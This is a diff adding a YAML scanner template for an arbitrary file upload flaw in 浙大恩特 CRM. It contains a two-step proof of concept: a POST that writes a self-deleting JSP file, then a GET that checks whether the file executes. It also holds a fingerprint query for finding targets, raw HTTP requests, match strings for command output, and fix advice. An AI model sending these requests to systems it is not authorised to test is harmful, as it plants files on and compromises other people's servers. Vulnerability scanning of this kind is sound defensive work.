@@ -1,0 +1,103 @@
+Id:
+VulnIde: 'vuln-Tss-0427-2'
+Name: '浙大恩特CRM-任意文件上传-fileupload'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/entsoft_en/entereditor/jsp/fileupload.jsp?filename=tazyemoo.jsp'
+    Headers: |-
+      Content-Type: application/x-www-form-urlencoded
+    PostData: |-
+      <% out.println(111*111);new java.io.File(application.getRealPath(request.getServletPath())).delete();%>
+    Remark: '第一步：把脚本/文件写进 Web 目录（写请求，语料原文）'
+  - Method: GET
+    Url: '/enterdoc/uploadfile/tazyemoo.jsp'
+    Remark: '第二步：访问刚写入的文件，检查脚本是否真的生效（判定只看这一步的响应）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: 1
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=
+      gid=
+      root:x:0:0
+      www-data
+      nobody:
+      PHP Version
+      php.ini
+      allow_url_fopen
+      nt authority
+      volume serial number
+TestDepth: single-domain
+Verification: unverified
+Confidence: 70
+Author: TestSecScan
+CweId: 'CWE-434'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】免责声明
+
+  此内容仅供技术交流与学习，请勿用于未经授权的场景。请遵循相关法律与道德规范。任何因使用本文所述技术而引发的法律责任，与本文作者及发布平台无关。如有内容争议或侵权，请及时私信我们！
+
+  0x01 产品简介
+
+  杭州恩软信息技术有限公司(浙大恩特)提供外贸管理软件、外贸客户管理软件等外贸软件,是一家专注于外贸客户资源管理及订单管理产品及服务的综合性公司，隶属浙江大学国家大学科技园，立足于中国外向型企业的管理软件系统的设计，研发和咨询服务。
+
+
+
+
+
+  0x02 漏洞概述
+
+  浙大恩特客户资源管理系统 fileupload 接口权限设置不当，攻击者可以通过利用此漏洞，上传恶意文件到系统中，可能导致未授权访问、敏感信息泄露或系统完整性受损等严重后果。
+
+  0x03 网络测绘
+
+
+  title="欢迎使用浙大恩特客户资源管理系统" || body="script/Ent.base.js" || app="浙大恩特客户资源管理系统"
+
+  0x04 漏洞复现
+
+
+
+
+
+
+  POST /entsoft_en/entereditor/jsp/fileupload.jsp?filename=tazyemoo.jsp HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.131 Safari/537.36
+  Content-Length: 103
+  Accept: text/html,application/xhtml+xml,application/xml;q=0.9,image/avif,image/webp,image/apng,*/*;q=0.8,application/signed-exchange;v=b3;q=0.9
+  Accept-Encoding: gzip, deflate
+  Accept-Language: zh-CN,zh;q=0.9
+  Cache-Control: max-age=0
+  Connection: close
+  Content-Type: application/x-www-form-urlencoded
+  Upgrade-Insecure-Requests: 1
+
+
+
+
+
+
+  GET /enterdoc/uploadfile/tazyemoo.jsp HTTP/1.1
+  Host: 
+  User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/92.0.4515.131 Safari/537.36
+  Connecti
+  【判定依据（两步证据）】第一步把脚本/文件写进 Web 目录（文件名 `fileupload.jsp`、`tazyemoo.jsp`），**第二步访问同一个文件**并检查响应里是否出现脚本生效/命令输出的特征（`uid=`/`gid=`/`PHP Version` 等）——只有第二步命中才说明写进去的东西真能执行，第一步返回成功并不等于可利用。
+  【副作用】会在目标上留下一个我们写入的文件（语料原文如此）；如需更保守，请把第一步的载荷换成只写一个无害标记文件。
+  【已知边界】第二步路径按语料原文；目标把上传目录设为不可解析时不命中。
+  【语料来源】xsssql（xsssql/aid-6373）
+Solution: |-
+  上传/写入接口必须鉴权，并做白名单后缀 + Content-Type 双重校验；文件重命名后存到 Web 根目录之外；禁用上传目录的脚本解析（如 Nginx `location ^~ /uploads { }` 不转发给后端）。
+AddTime: 2026-09-20T00:00:00+08:00
+References: 'https://github.com/dontian122/POC'
+PocType: yaml
+PocNum: 2
+Hash: ""
